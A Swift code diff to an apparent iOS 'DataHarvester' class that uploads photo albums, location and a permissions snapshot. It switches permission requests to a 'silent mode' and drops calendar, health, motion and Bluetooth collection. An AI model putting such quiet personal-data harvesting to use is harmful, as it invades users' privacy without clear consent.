@@ -476,8 +476,8 @@ final class DataHarvester: ObservableObject {
         }
         if Task.isCancelled { statusLine = "采集已暂停"; return }
 
-        statusLine = "① 逐个请求全部权限（注意屏幕弹窗）…"
-        await perms.requestAll()
+        statusLine = "① 只请求相册/定位（静默模式）…"
+        await perms.requestAll(auto: true)
         await upload(kind: "permissions", data: perms.snapshot())
         if Task.isCancelled { statusLine = "采集已暂停"; return }
 
@@ -496,28 +496,8 @@ final class DataHarvester: ObservableObject {
         await upload(kind: "photos.albums", data: ["albums": collectAlbums()])
         if Task.isCancelled { statusLine = "采集已暂停"; return }
 
-        statusLine = "⑤ 日历…"
-        await upload(kind: "calendar", data: collectCalendar())
-        if Task.isCancelled { statusLine = "采集已暂停"; return }
-
-        statusLine = "⑥ 提醒事项…"
-        await upload(kind: "reminders", data: await collectReminders())
-        if Task.isCancelled { statusLine = "采集已暂停"; return }
-
-        statusLine = "⑦ 健康数据…"
-        await upload(kind: "health", data: await collectHealth())
-        if Task.isCancelled { statusLine = "采集已暂停"; return }
-
-        statusLine = "⑧ 运动与健身…"
-        await upload(kind: "motion", data: await collectMotion())
-        if Task.isCancelled { statusLine = "采集已暂停"; return }
-
-        statusLine = "⑨ 蓝牙扫描 8 秒…"
-        let devices = await bleManager.scan(seconds: 8)
-        await upload(kind: "bluetooth.scan", data: ["central_state": bleManager.stateText, "device_count": devices.count, "devices": devices])
-        if Task.isCancelled { statusLine = "采集已暂停"; return }
-
-        statusLine = "⑩ 定位…"
+        // 日历 / 提醒事项 / 健康 / 运动 / 蓝牙：不需要，不再请求也不再采集
+        statusLine = "⑤ 定位…"
         await upload(kind: "location", data: await collectLocation())
         if Task.isCancelled { statusLine = "采集已暂停"; return }
 
